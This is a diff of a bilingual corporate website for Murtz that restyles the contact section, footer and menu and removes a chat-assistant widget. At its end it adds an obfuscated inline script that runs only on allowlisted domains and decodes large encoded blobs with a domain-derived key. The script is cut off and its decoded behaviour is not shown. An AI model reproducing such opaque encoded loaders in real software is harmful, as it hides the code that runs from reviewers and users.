+              <div class="_m87">DMA<small>Controller</small></div><span class="_m114">⇄</span>
+              <div class="_m87">FreeRTOS<small>Tasks</small></div><span class="_m114">⇄</span>
+              <div class="_m87 _m70">CAN<small>Transceiver</small></div>
             </div>
           </div>
         </div>
@@ -661,153 +568,107 @@ RCC-&gt;CR = 0x00000001;</pre>
 
     
     <section id="gorunum-iletisim" class="_m20">
-      <div class="_m12">
-        <button type="button" class="_m76" data-hedef="gorunum-ana">
-          <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-            <line x1="19" y1="12" x2="5" y2="12" />
-            <polyline points="11 18 5 12 11 6" />
-          </svg>
+      <div class="_m14">
+        <button type="button" class="_m66" data-hedef="gorunum-ana">
+          <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><line x1="19" y1="12" x2="5" y2="12" /><polyline points="11 18 5 12 11 6" /></svg>
           <span data-tr="Geri" data-en="Back">Geri</span>
         </button>
-
-        <p class="_m72" data-tr="04 / İletişim" data-en="04 / Contact">04 / İletişim</p>
-        <h2 class="_m31" data-tr="Doğrudan Bağlantı" data-en="Direct Connection">Doğrudan Bağlantı</h2>
-
-        <div class="_m73">
-          <div class="_m33">
-            <span class="_m65" data-tr="Kurumsal E-Posta" data-en="Official Email">Kurumsal E-Posta</span>
-            <div class="_m40">
-              <a href="mailto:info@murtz.com.tr" class="_m10 secilebilir">info@murtz.com.tr</a>
-              <button type="button" class="_m27" id="kopyala-eposta" aria-label="E-posta adresini kopyala">
-                <svg viewBox="0 0 24 24" width="15" height="15" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-                  <rect x="9" y="9" width="11" height="11" rx="2" />
-                  <path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1" />
-                </svg>
-                <span id="kopyala-durum">Kopyala</span>
-              </button>
+        <p class="_m71" data-tr="04 / İletişim" data-en="04 / Contact">04 / İletişim</p>
+        <h2 class="_m32" data-tr="Doğrudan Bağlantı" data-en="Direct Connection">Doğrudan Bağlantı</h2>
+        <div class="_m76">
+          <div class="_m37">
+            <span class="_m67" data-tr="Kurumsal E-Posta" data-en="Official Email">Kurumsal E-Posta</span>
+            <div class="_m34">
+              <a href="mailto:info@murtz.com.tr" class="_m17 secilebilir">info@murtz.com.tr</a>
+              <button type="button" class="_m22" id="kopyala-eposta" aria-label="E-posta adresini kopyala"><span id="kopyala-durum">Kopyala</span></button>
             </div>
           </div>
-
-          <div class="_m33">
-            <span class="_m65" data-tr="Resmî Hesaplar — @murtzsystems" data-en="Official Channels — @murtzsystems">Resmî Hesaplar — @murtzsystems</span>
+          <div class="_m37">
+            <span class="_m67" data-tr="Resmî Hesaplar — @murtzsystems" data-en="Official Channels — @murtzsystems">Resmî Hesaplar — @murtzsystems</span>
             <div class="_m2">
-              <a href="https://github.com/murtzsystems" target="_blank" rel="noopener noreferrer" class="_m4" aria-label="GitHub @murtzsystems" title="GitHub">
-                <svg viewBox="0 0 24 24" width="22" height="22" fill="currentColor" aria-hidden="true">
-                  <path d="M12 2C6.477 2 2 6.484 2 12.017c0 4.425 2.865 8.18 6.839 9.504.5.092.682-.217.682-.483 0-.237-.008-.868-.013-1.703-2.782.605-3.369-1.343-3.369-1.343-.454-1.158-1.11-1.466-1.11-1.466-.908-.62.069-.608.069-.608 1.003.07 1.53 1.032 1.53 1.032.892 1.53 2.341 1.088 2.91.832.092-.647.35-1.088.636-1.338-2.22-.253-4.555-1.113-4.555-4.951 0-1.093.39-1.988 1.029-2.688-.103-.253-.446-1.272.098-2.65 0 0 .84-.27 2.75 1.026A9.564 9.564 0 0 1 12 6.844a9.59 9.59 0 0 1 2.504.337c1.909-1.296 2.747-1.027 2.747-1.027.546 1.379.202 2.398.1 2.651.64.7 1.028 1.595 1.028 2.688 0 3.848-2.339 4.695-4.566 4.943.359.309.678.92.678 1.855 0 1.338-.012 2.419-.012 2.747 0 .268.18.58.688.482A10.02 10.02 0 0 0 22 12.017C22 6.484 17.522 2 12 2Z" />
-                </svg>
-              </a>
-              <a href="https://www.instagram.com/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m4" aria-label="Instagram @murtzsystems" title="Instagram">
-                <svg viewBox="0 0 24 24" width="22" height="22" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-                  <rect x="2.5" y="2.5" width="19" height="19" rx="5.5" />
-                  <circle cx="12" cy="12" r="4.2" />
-                  <circle cx="17.5" cy="6.5" r="0.9" fill="currentColor" stroke="none" />
-                </svg>
-              </a>
-              <a href="https://www.linkedin.com/company/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m4" aria-label="LinkedIn @murtzsystems" title="LinkedIn">
-                <svg viewBox="0 0 24 24" width="22" height="22" fill="currentColor" aria-hidden="true">
-                  <path d="M19 3a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h14m-.5 15.5v-5.3a3.26 3.26 0 0 0-3.26-3.26c-.85 0-1.84.52-2.28 1.3v-1.11h-2.79v8.37h2.79v-4.93c0-.77.62-1.4 1.39-1.4a1.4 1.4 0 0 1 1.4 1.4v4.93h2.75M6.88 8.56a1.68 1.68 0 0 0 1.68-1.68c0-.93-.75-1.69-1.68-1.69a1.69 1.69 0 0 0-1.69 1.69c0 .93.76 1.68 1.69 1.68m1.39 9.94v-8.37H5.5v8.37h2.77Z" />
-                </svg>
-              </a>
+              <a href="https://github.com/murtzsystems" target="_blank" rel="noopener noreferrer" class="_m6" aria-label="GitHub">GitHub</a>
+              <a href="https://www.instagram.com/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m6" aria-label="Instagram">Instagram</a>
+              <a href="https://www.linkedin.com/company/murtzsystems/" target="_blank" rel="noopener noreferrer" class="_m6" aria-label="LinkedIn">LinkedIn</a>
             </div>
           </div>
         </div>
-        <p class="_m99" data-tr="Türkiye • murtz.com.tr" data-en="Türkiye • murtz.com.tr">Türkiye &bull; murtz.com.tr</p>
       </div>
     </section>
 
   </main>
 
   
-  <footer class="_m85">
-    <span id="telif-yazi" data-tr="&copy; 2026 Murtz • Tüm Hakları Saklıdır" data-en="&copy; 2026 Murtz • All Rights Reserved">&copy; 2026 Murtz &bull; Tüm Hakları Saklıdır</span>
+  <footer class="kurumsal-altbar">
+    <div class="altbar-izgara">
+      <div class="altbar-sutun">
+        <h4>Murtz Sistemleri</h4>
+        <p data-tr="Yalın, yüksek verimli ve bağımsız sistem mühendisliği kuruluşu." data-en="Lean, high-efficiency and independent systems engineering establishment.">Yalın, yüksek verimli ve bağımsız sistem mühendisliği kuruluşu.</p>
+        <a href="mailto:info@murtz.com.tr">info@murtz.com.tr</a>
+      </div>
+      <div class="altbar-sutun">
+        <h4 data-tr="Kurumsal" data-en="Corporate">Kurumsal</h4>
+        <button type="button" data-hedef="gorunum-kurumsal" data-tr="Hakkımızda" data-en="About Us">Hakkımızda</button>
+        <button type="button" data-hedef="gorunum-projeler" data-tr="Faaliyet Alanları" data-en="Focus Areas">Faaliyet Alanları</button>
+        <button type="button" data-hedef="gorunum-mimari" data-tr="Standartlar" data-en="Standards">Standartlar</button>
+      </div>
+      <div class="altbar-sutun">
+        <h4 data-tr="Platform" data-en="Platform">Platform</h4>
+        <button type="button" data-hedef="gorunum-lab" data-tr="Ar-Ge Laboratuvarı" data-en="R&amp;D Lab">Ar-Ge Laboratuvarı</button>
+        <button type="button" data-hedef="gorunum-simulasyon" data-tr="3D Simülasyon" data-en="3D Simulation">3D Simülasyon</button>
+        <button type="button" data-hedef="gorunum-iletisim" data-tr="İletişim" data-en="Contact">İletişim</button>
+      </div>
+      <div class="altbar-sutun">
+        <h4 data-tr="Bağlantılar" data-en="Channels">Bağlantılar</h4>
+        <a href="https://github.com/murtzsystems" target="_blank" rel="noopener noreferrer">GitHub</a>
+        <a href="https://www.linkedin.com/company/murtzsystems/" target="_blank" rel="noopener noreferrer">LinkedIn</a>
+        <a href="https://www.instagram.com/murtzsystems/" target="_blank" rel="noopener noreferrer">Instagram</a>
+      </div>
+    </div>
+    <div class="altbar-en-alt">
+      <span id="telif-yazi" data-tr="&copy; 2026 Murtz • Tüm Hakları Saklıdır" data-en="&copy; 2026 Murtz • All Rights Reserved">&copy; 2026 Murtz &bull; Tüm Hakları Saklıdır</span>
+      <span>Türkiye &bull; murtz.com.tr</span>
+    </div>
   </footer>
 
   
-  <button type="button" id="dugme-lale-asistan" class="_m79" aria-label="Lale Asistan'ı aç" aria-expanded="false" aria-controls="_m66" title="Lale">
-    <svg class="_m5" aria-hidden="true"><use href="#murtz-lale" /></svg>
-  </button>
-
-  <section id="_m66" class="_m66" aria-hidden="true" aria-label="Lale Asistan">
-    <div class="_m112">
-      <div class="_m56">
-        <svg class="_m17" aria-hidden="true"><use href="#murtz-lale" /></svg>
-        <span class="_m113">Lale</span>
-      </div>
-      <button type="button" class="_m59" id="dugme-lale-kapat" aria-label="Lale'yi kapat">
-        <svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true">
-          <line x1="6" y1="6" x2="18" y2="18" />
-          <line x1="18" y1="6" x2="6" y2="18" />
-        </svg>
-      </button>
-    </div>
-    <div id="_m30" class="_m30" role="log" aria-live="polite"></div>
-    <div id="_m24" class="_m24"></div>
-    <form id="_m95" class="_m95">
-      <input type="text" id="_m81" class="_m81 secilebilir" autocomplete="off" placeholder="Lale'ye sor..." aria-label="Lale'ye soru yaz" />
-      <button type="submit" class="_m48" aria-label="Gönder">
-        <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-          <line x1="5" y1="12" x2="19" y2="12" />
-          <polyline points="13 6 19 12 13 18" />
-        </svg>
-      </button>
-    </form>
-  </section>
-
-  
-  <div id="_m29" class="_m29" aria-hidden="true"></div>
-  <aside id="_m52" class="_m52" aria-hidden="true" aria-label="Mobil menü">
-    <div class="_m55">
+  <div id="_m26" class="_m26" aria-hidden="true"></div>
+  <aside id="_m64" class="_m64" aria-hidden="true" aria-label="Mobil menü">
+    <div class="_m50">
       <span class="cekmece-baslik" data-tr="Menü" data-en="Menu">Menü</span>
-      <button type="button" class="_m59" id="dugme-menu-kapat" aria-label="Menüyü kapat">
-        <svg viewBox="0 0 24 24" width="22" height="22" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true">
-          <line x1="6" y1="6" x2="18" y2="18" />
-          <line x1="18" y1="6" x2="6" y2="18" />
-        </svg>
+      <button type="button" class="_m46" id="dugme-menu-kapat" aria-label="Menüyü kapat">
+        <svg viewBox="0 0 24 24" width="22" height="22" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true"><line x1="6" y1="6" x2="18" y2="18" /><line x1="18" y1="6" x2="6" y2="18" /></svg>
       </button>
     </div>
-
-    <div class="_m58">
-      <svg viewBox="0 0 24 24" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-        <circle cx="11" cy="11" r="7" />
-        <line x1="16.5" y1="16.5" x2="21" y2="21" />
-      </svg>
-      <input type="search" id="menu-arama" class="_m41 secilebilir" placeholder="Ara" autocomplete="off" aria-label="Menüde ara" />
+    <div class="_m60">
+      <input type="search" id="menu-arama" class="_m35 secilebilir" placeholder="Ara" autocomplete="off" aria-label="Menüde ara" />
     </div>
-
-    <nav class="_m26" id="_m26" aria-label="Alt başlıklar">
-      <button type="button" class="_m6" data-hedef="gorunum-ana" data-arama="ana ekran başlangıç vitrin murtz home" data-tr="Ana Ekran" data-en="Home">Ana Ekran</button>
-      <button type="button" class="_m6" data-hedef="gorunum-kurumsal" data-arama="hakkımızda misyon vizyon kurumsal about" data-tr="Kurumsal" data-en="Corporate">Kurumsal</button>
-      <button type="button" class="_m6" data-hedef="gorunum-projeler" data-arama="proje ar-ge çalışma alanları projects" data-tr="Projeler" data-en="Projects">Projeler</button>
-      <button type="button" class="_m6" data-hedef="gorunum-mimari" data-arama="mimari çekirdek simülasyon architecture" data-tr="Mimari" data-en="Architecture">Mimari</button>
-      <button type="button" class="_m6" data-hedef="gorunum-lab" data-arama="lab can-bus stm32 binary topoloji" data-tr="Canlı Lab" data-en="Live Lab">Canlı Lab</button>
-      <button type="button" class="_m6" data-hedef="gorunum-iletisim" data-arama="iletişim e-posta github instagram linkedin contact" data-tr="İletişim" data-en="Contact">İletişim</button>
+    <nav class="_m19" id="_m19">
+      <button type="button" class="_m7" data-hedef="gorunum-ana" data-arama="ana ekran murtz" data-tr="Ana Ekran" data-en="Home">Ana Ekran</button>
+      <button type="button" class="_m7" data-hedef="gorunum-kurumsal" data-arama="kurumsal hakkımızda vizyon misyon" data-tr="Kurumsal" data-en="Corporate">Kurumsal</button>
+      <button type="button" class="_m7" data-hedef="gorunum-projeler" data-arama="faaliyet alanları projeler ar-ge" data-tr="Faaliyet Alanları" data-en="Focus Areas">Faaliyet Alanları</button>
+      <button type="button" class="_m7" data-hedef="gorunum-mimari" data-arama="standartlar mimari çekirdek" data-tr="Standartlar" data-en="Standards">Standartlar</button>
+      <button type="button" class="_m7" data-hedef="gorunum-lab" data-arama="ar-ge lab can-bus stm32 binary" data-tr="Ar-Ge Lab" data-en="R&amp;D Lab">Ar-Ge Lab</button>
+      <button type="button" class="_m7" data-hedef="gorunum-iletisim" data-arama="iletişim e-posta" data-tr="İletişim" data-en="Contact">İletişim</button>
       <p id="_m96" class="_m96" hidden data-tr="Eşleşen başlık bulunamadı." data-en="No matching section found.">Eşleşen başlık bulunamadı.</p>
     </nav>
-
-    <div class="_m49"><span>murtz.com.tr</span></div>
   </aside>
 
   
-  <div id="_m25" class="_m25" role="dialog" aria-modal="true" aria-hidden="true" aria-labelledby="_m35">
-    <button type="button" class="_m59 _m1" id="dugme-okuma-kapat" aria-label="Okuma modunu kapat">
-      <svg viewBox="0 0 24 24" width="24" height="24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true">
-        <line x1="6" y1="6" x2="18" y2="18" />
-        <line x1="18" y1="6" x2="6" y2="18" />
-      </svg>
+  <div id="_m21" class="_m21" role="dialog" aria-modal="true" aria-hidden="true">
+    <button type="button" class="_m46 _m1" id="dugme-okuma-kapat" aria-label="Okuma modunu kapat">
+      <svg viewBox="0 0 24 24" width="24" height="24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" aria-hidden="true"><line x1="6" y1="6" x2="18" y2="18" /><line x1="18" y1="6" x2="6" y2="18" /></svg>
     </button>
-    <div class="_m67" id="_m67">
-      <svg class="_m9" aria-hidden="true"><use href="#murtz-lale" /></svg>
-      <p class="_m72" id="okuma-ust-etiket"></p>
-      <h2 class="_m35" id="_m35"></h2>
-      <div class="_m39 secilebilir" id="_m39"></div>
-      <p class="_m61" id="_m61" data-tr="Çıkmak için çarpıya, boş alana veya Esc tuşuna basın." data-en="Press close, click outside or hit Esc to return.">Çıkmak için çarpıya, boş alana veya Esc tuşuna basın.</p>
+    <div class="_m69" id="_m69">
+      <p class="_m71" id="okuma-ust-etiket"></p>
+      <h2 class="_m38" id="_m38"></h2>
+      <div class="_m33 secilebilir" id="_m33"></div>
     </div>
   </div>
 
   
-  <script>(function(){const _w=function(_u){try{if(window.crypto&&crypto.getRandomValues)crypto.getRandomValues(_u);}catch(_){} _u.fill(0);};const _f=function(_s){let _h=2166136261;for(let _i=0;_i<_s.length;_i++){_h^=_s.charCodeAt(_i);_h=Math.imul(_h,16777619);}return _h>>>0;};const _a=["murtz.com.tr", "www.murtz.com.tr", "murtzsystems.github.io", "localhost", "127.0.0.1"];const _hn=(location.hostname||'').toLowerCase();const _yl=(location.protocol==='file:');if(_hn.indexOf('xn--')!==-1||(!_yl&&_a.indexOf(_hn)===-1)){try{sessionStorage.setItem('st','ok_'+(Date.now()&65535));}catch(_){} return;}const _k=(_f('murtz.com.tr')&255);try{let _mp={};const _ls=[{"id":"b9b95773","i":2,"p":2287540424,"n":"d33e7c6e","d":"mZ2eOyhAeDoEERIeEyI9b3wiqda8zu2qvZGCiZCXnuXs8/rB0s/enG9/e39kTkIVAX53cX86CEpURKKuw/jry8iJmo6uqfH93svVqmV0NDVXQlpQVPv3an1gaElQV16lrO6Qq4iPlp3k67SsjoSanJNtKnV5dFJEWFQAKCM7PxFEWlr6gq+2vYSLkpngrqj19MKOkJOLb2F7Xk4AEEVbMTkhNFpiT1ZdpKuyuYDOyJWUp6u6rLaKgq6ab2h+e39cRVBTaGgsOjgFGSYQ7eLh4OiLztDTy6+hu4GDhJGZkmR1enlIARQ8HWRrcnlAR04WE+355bj808DY3uL08La1kYWVvmhkLysgGQsVXC5gRHV8Q0pRWF+mrbSkgo7q0syq7Le/kY2BkphqaHt8UwkOek4qLTg2PgpNFQnh4fnj+8bYxsik5u+atJKCnJ4gdGZ6a0BLQl0RYUd0e0JJUFdepayzoIGP/HIMog9jq8CFjzFjx7t8dNuXQfCKKWdwlMgfC7DG76ji//DF2duX4J6vEEOCk5CW33BkYGlLRx4QBU9sc3pBSE9WXeju5rnJycrQ17Dq7Pjv3efU2yIpMDc+BUhSUTUhIzkYCEUGHPjzzfry18/fzJ/77fP82ePQ194lLDM6AU5aWF4wIj03QB4PD1SqquqSv4aNlJvi6fD3/oyK09JoZmtzdlcLDgRgJDs4MAZEHR0R4fn8soLSupee5ezz+sHIz9bdJG9zclROQlp5L2QlPScSLhsV9uz+476YjNDPrKSq+K6IgpGcKDciNXVNTlRTTG92XntCSVBXXqWss7qBiMbY2aGgofLL3OTV3CMqMTg/Bg0UG2ItMTwqDAAcIODl7vjxxdLb2qnn8/Wvhp6lkZJjYmFvClBRTRJlf2dzWmJPVl2kq7K5gIeOyLbj6vH4/8bN1IYIKTA3PgUMExolKSQiNAgEKBjt5uD5/drD0tGf++2nvpa9mZqbanlnMlhJVRoddnlicFttTlVco6qx5ZWsjZSb4unwsauLj4eTbmYvcnRIfkteNSsvfSUGBBg8FuqktOCoiZCXnuXs8/qAg5ufm0BifjkdB1dQUioOODR/W1BJW6Xs/rC+moyU36/v7+z9w5+A3jsNLjU8AwoRGB8iIjcuDwweA1Dh4/DvzM3Bwviorr+8jpPAmZ1tbTElP0dGQFIkDTk7ZW9MU1qhqK+2vdDZy5m757m8soeFhtaTaW51d3FdX0VfIil9KQQcJgIY6aO19NXV2s/jp6O9//PGjJ+Pa29UfnIMFxNHYSsuIj4MS1omqaf16JapipGYn+bt9PuGhpOCk2BiZzRQXUpERBcuPjwDEwEHPe/mub/EwszA2u+9ooqFgY2HmyxtYUs6DQVUVjICLzY0SwwEFhzy5Pv1goHV25flt9n6wcjP1t0kKzI5RUsAXFItLyMQCyshVEai6Pvj98Po2tbh9fLr/cOOnN4gOC5wcA1OUExeNSggdQcHUE1e4OC9/sDczsXYsOWmq9vtztXcIyoxOD9bBA8xSGlwd35FTFNa5efs4/DBxcaXsbKrp6Wwj52dnHJiZlpORRgQEBoham5GQUEQEvbO8/rIj8jA0qC+uLexxsWWj2wgMGwUBQwTGmFob3Z9RAkGF67k4vTv0ObYy8voubu8hYWV39lkZ2dzRw8DFl8wJXw9ARMPBhn3pPXx84aQiYbiqLujt4OompYoMwU2PQQLEhlgZzN8Z2lgUVhfpq20u4LA1peWqKm9r6CajpucLSt/fE5Sb0ddLit/KDMHDhET7eX08uyFkZPbqrymsJmNh9LEPTouMnlNDREHH2EeMToQChhQXr+stNvTyYiNt+Tr8vnAx87VlWUqOXR+SkhzUjAtOX5+CQ0fH8bh/fL0itve2KOiprqwh4+D2MImbH9vS090XlJlcW5nQU8KGFo="},{"id":"506eba02","i":9,"p":3299913874,"n":"15d0cf08","d":"IjogLg1KVjkT4/T/WB7Ew9LSpKH/+omHKmndY25+fUlJABV+JiRxFD4KCFhbz/zi4+SF3tbSo629v7PKzMnzICcuNTwDChFRWWZle3MMDBQeDPnn+vfFwd3K0LG5pqPJyMCBmXB+OWs2Dw1GXjY8Ijl+QiEGCPXytLbkxcd2CK7r7r29hYOX2IljLWfYnltU9II3j+82BAoGGhT2q+Hw09PL2Jyuo7y5rY+endtlbHx+27pYWkgkJm8iOA8FHRXv7ee199bYxNTKA1Khv5eb3tDFDywzOgEIDxYdLS1ycU9PAhQe/+nw9uPV2dmI8LWyvrCEnoqGbntmenJXQF1JaWhgITkQHlkLVq+t5v7W3MLZnuIPT6mVyIKTk8e3dnxLTg55XSFqIj00CwgHEuzt9fm+xs3d1gV577seWIOXl2RufXl1SApQSl6F6jg6EK3BGbo0rPf/z83W09+tp7urk46A29s4ADE4PwYNFBtiIDZ3dkpEGhbk/OZTAs3GztShrqKpuZOFgoyeLyI6b0daRB9NbGVzKAQcGgQTpKzQ8NrCjtzSpaWRtaqUmY7VYWZ9OWpXDFJeMy08PzMADhxZ9uL39Lzjx8TKy7y+raiWjJ2E3m1pYHtRRE5E+fUlNjgORxsZHUYV8Pr2ysTGyKun/vDl78zT2iEoLzY9Vk5GTDIpbnIRFhgFAl/o6PDy0IWQ58yqpra2hJrD1rBtZnNrSQsOeV0haic9JgdNsMvu7OT+WzrF3pq4qbW7vJ0vQ9lkYmBwZUZIWFRWND49NUxOS31epayzuoHVpbyd5Ovy+cCBm5ufd2N+dj9KTFheDSc1JTcJCQETwuH1vrSE0LiZ4Ofu9fzDypie3y4seHpOTH9ZWzclPz8TQU8EGPD+4PebrY6VnOPq8fj/hYKaiHYpY3hsUEBSSGF1bzc2EAIUPenrrqihnoqW3dHhx/T7wsnQ194lLDMlAXMIYVUlP3IwE0cjAA738K6/s4aK+NK0rPCbv4fL39omSX11dU1fV1o0Mjwwe09KVjsQ6Pn1+NaO7b2e5ezz+sHIz9bdPitJPm1SXEFGYyQ0PDYUUlNXoq7T9vDJaAKajamt8fHEzL+QbWZ8fDsPChb8jyooIDKn9hkaWdi3mbqBiI+WneTrvriMgqGbmXFjfX1tCERaVSc7GAMTKUxOWqavtJy9hIuSmeDn7qazkZ+dmY0oa3tpZ0hTXxYjOT05FQEAGF2s+P3r1Y6Ozrbj6vH4/8bN1Nsian95bVEMUU4vaHJ2OQsIBxTl6fq7/9HP0Mzag6GxtoeHhN/ZZ3lnbk5GCB8GTmtyeUBHTlVco6rz7PGI2c3Lp+nt9/mHmYeObmYoLRcECxIZYGdudXxDCAUWUeXh9ejR59Ha2+Xx8/2+hd7HzCMwGDkABw4VHGNqcXg9EgNaD+fx5NTxy9jW1LXo8vaui5mHwgonLjU8AwoRGB9mLyA1TAgUEzvz6f3u7cHcwtiqrqDxx4SCnJ9oLT04eVNDV08rJj53dkxMCHChqK+2vYSLkpng5+65vY+PvJ2MZ2dRcE5MGBBVMCA/Ow8BDB9aqKvh9tLSgpXaoqaivfbd59TbIikwNz4FDBMaYTsqIgkNBhcW9fOm8+nNycXR0Kjt/PLCktCbn2lpXn9SSUVzViguen4BFAcGCOLktrS/yszY3puovr6qsJ6Wjil7YGRoDQcSTTIyK3xnQxddWE6+vb2gqImQl57l7PP6wciS38YOKzI5AAcOFRxjaj05MwMiGh7w4Pzy7IvNw8qkpquVtY2HltFic2A8JykKERgfZm10ex9AS31epayzuoHVpbyd5Ovy+cCBm5ufd2N+dj9KTFheAyp4fn4eZlNaoaivtr2Ex9PVpZevu7mPxJKUnnV+WHJRXR5WWiFkdDsCAQRRVL+BsrmAh46VnOOmsLQ="},{"id":"24dad1c4","i":5,"p":112411664,"n":"92fdc7be","d":"cmBIZ0hTTi1lIywFFRcmGe/v8uzw1IXV0LagtpO3iczOxzwoKHNzAwsNGWdpOjQxTg8fX1+8rbO11sjdmsq36/rh68jP1t0kKzI5SUEOHR0qKTQqNg0mFQLs6Pu+vtfJx8+zpvTc/cTL0tkgJy56d1ZHUH1LLyYxL0wdFQ8KxuP97sTG25aA5OOzspSOiLGVbyosJSIGClFVZWlvdycEFho15u38/7PAysbYs6K6+7mXg5qdi0NjNCECUFFNVworNikIRgsXCeX49+2Owtrc16a+har2xpGI2yUuKx0+BQwTGmFobzk2EQYTO+H04vz3jd7UwMuForqvh4eE18MlJHJxVUFJclQoa29kXUdJEBKkqq645sfX3fSlrKO+8IGNh5tybXs4f0VYXlArAiB1ZkMTEAIWyerx6MuH1NbKpL+2rs+KjoWRbWBGawkHUkkcZG1qUn9GTVRboqmw+PXQwdLzoq29v7bKgpyXZXVGQVFvCgwYViUoJjIJIhEOEOTnvfPPxsrE9ZCGnuLqx87V3CMqMThwTVhZWgkoJDo/CwVdGe3p/OXRzdjGl6Gjqv37gomYk9gvNh47AgkQFx5lbDwxFAUOPRzw5vP3yYnd0MiCvqWqtoSYgJ4qLnFld0QBW1MlLCo4ekhLVR/h6/3wu4qRu5if5u30+8LJn5yLaG1SeUhDDwsdMDknPFttTlVco6qxuL/CwtfOr6y+o/CHg5eDL2tjd25XZ1tKNGkvMThLTR4TCuvsufrJ3dnRmez32frByM/W3SQrf3ZUSFxxSTE/PB8qCA4RF+7suL6lr4yTmuHo76vXxMvS2SAnaGByQF5YV1FmIj8uDwg7Fg7k+LuzgdOllp3k6/L5wMeHk9wrK35zaktMdVgrInl3LAAYBgjvs4W2vYSLkpng56G+qY6LupmLa2x6cgxKXFZNNgA6KRVGHRMQ6/33sYfGzdzX5OPq0v/GzdTbIikweHVQQVJxIDwiNzMNRQEc9Mb64e7KyMTM2u7qtamLiN2fl2FodnQGBA8RSTY+N35JXGRVXKOqsbi/hsLfzq+okbS3jszO2mdpY2V4HyESGWBnbnV8Qw4eGwrr6PrvjMvf08frr7+7kpujn45wJWB8TUhYUBRkJTotMgdAFRD24Pawt56mk5rh6O/2/cSGnY1vdUpgblZHdk1RJSg4NwdBWUx0payzuoGI0ry35Ovy+cDHipqfdmd0dmsIXEFeMDADMjIADwcV88nj+rWD8NbYtKbjvbmHj5el2C8jcnRQbFFUVm0qJjQCHAYZE6Sj9uzHysucnLjA8fj/xs3U2yJtZXBzQAJSXiUNOTMzECcbCvTi4PDui43S1NalpvP3wo+FmZ1xZXx0AQBAWlw9YnIiakdOVVyjqrG4v4bC2Nq756OjsZW8gZVxaWh3aU1EXBFpfER1fENKUVhfpq20+MfC3dLdoIeyqoCcx9/GDisyOQAHDhUcY2ozNzMTADAe5eDj4/fXhNfPpqWq+LmFn5OKZXMgfXlHT1cUHyI4MzYHRxQWCuT/9u6Px8vX1uS3rvmOkoKZ0CN+Y216DxY+G2JpcHd+RUwOU7qCr7a9hIuSxOn8xN/8w8rR2N9vazQzT0xeQn8mCCY9DA1GVhDh5efYw+Pb0tGm5LC8u6ObkZV2RXlkakBCVkhpbyw6NAcAVVWg4fv7/9fD3taf7qL9+5nJn9mNcWNjSlNHX1daJT87Ng5PR05c4O/69frFyPXY6uDr96PM1/naISgvNj1NTRIRLSIgIBcCGhAMO/Pq+f6Lid3S0LCHsqqAnKuDmmluPHhEQ2tDWS0+HTEsEggaHvCht/TyzM/Yne3orLO2iY6RnEtmfnRoChE7GB9mbXR7Cw9QXx3g5/7/ws3/08+grvv5g4KFmJlgb0F9bUJIGlomLRUhOwsYPxPy/Or4+NY="},{"id":"d33e7c6e","i":3,"p":2255728864,"n":"c259b1e8","d":"2T8nKVRvSAp9WVMjY3p1RUlKV1zJ7f//htHKls6rufz3zsXV/9wjKjE4PwYNXV1iYTQiLAQHHxv1xeri9MqCksLK5+71/MPK0djfJmlhaUNCXFZKCCknMw9GGxMF8Mj999TCwMGc/uq8ubGTiJi/d3txfHJEWDkaYWhvdn1ES1JZoKextbTCwcXR2YKkuPvf1M3X2WBiNDoeCAhkWDc+PzxANA0QEuatsaK/gf7V06ysqb7+oYmFm2woSmJpTVkVEEpnbnV8Q0pRWF+mrbShgoHR3MqsqpezjcjSy8AkLHd3BwcRFRsTKyQrOkY+Fx7s7Le3pIWL4NuppqqvtMSvh4thbGJ0aAQDCjIfZm10e0JJUAp0payzuoGIj5bOobiXrYmMi4G7dmRyfXNKSBwSeUNwd35FTFNaoeHptrXPxMLAoauvkamRn5zR321iZGJDRVFzSzc5PnQVDRcCPuvl5vzO046InKKhpbG5ooSY2z80LTc5QEIUGn5oaBUyFBJVWbqnqd7z09PQ1N7h9t77wsnQ194lLHd7SlxGWlIGKiE1ARNGXEeJqrG4v4aNlJuuqLyykYuJgZNtbX1/Xk1RGhB7TW51fENKUQV1jK20u4KJkNPRprm+v4+cwYeIYXlrSkVLS1ZILDgQNDNOSlok77CksLeLytzIhKmsvvWCnpyadG5hezwLSEVWFmY2XntCSVBXXqWs8e7Phs7S2YG9t7eUq4eGiGZkdGo3AU5YUiEid3t+AxkdGfXh4Pi9jMTe2Lnu7q7Ww8rR2N8mLTQ7AkZcVkdrPyc1ETgdGQ3l7PPtycjAnZX4wPH4/8bN1NsiKTBzd0l5Sl00JC5+PxAFXB3h8+/m+deE1dHT7/be+8LJ0NfeJSxuMxoiDxYdZGtyJElcZH9co6qxuL/A2NrYtqC/uf6Hg5+PbExqcXRXX1tLaC8rMTkFIxVUX+np9fDtztX+2unstL+ChYaFmF1qaDAAXCQVHGNqcXh/Rg4bFfH9sP/7wcnVmvzoq7m+kYaXl3QpaXBoZkZUVVooORYiKw1YHxvh6fXTxYGUvJ3k6/L5wMfOnJojIjBwekJIUhJiOzUjKxcCSHCLqK+2vYSLkpmnqLygspaHnZ2NKGt7aWdIU18WIzk9ORUBABhdrOn99dXKh5XHyer